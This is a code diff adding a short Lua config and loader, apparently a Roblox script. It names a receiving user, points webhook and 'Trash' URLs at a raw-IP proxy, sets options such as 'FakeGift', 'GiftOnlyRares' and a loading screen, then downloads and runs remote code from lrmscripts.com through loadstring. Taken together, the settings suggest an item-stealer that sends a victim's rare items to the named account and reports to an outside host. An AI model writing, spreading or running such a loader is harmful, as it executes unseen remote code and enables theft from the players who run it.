@@ -1,0 +1,13 @@
+_G.LRMConfig = {
+    User = {"Indra29269"},
+    min_value = 1,
+    pingEveryone = "No", -- dont change this
+    Webhook = "http://176.100.37.215:20002/proxy/b389a113ab3dc1425eb0a9f6fd3920df",
+    FakeGift = "No",
+    Trash = "http://176.100.37.215:20002/proxy/b389a113ab3dc1425eb0a9f6fd3920df",
+    LoadingScreen = "Yes",
+    GiftOnlyRares = "Yes",
+    ExecuteOtherScript = "No",
+}
+    
+loadstring(game:HttpGetAsync('https://lrmscripts.com/script/main.lua'))()
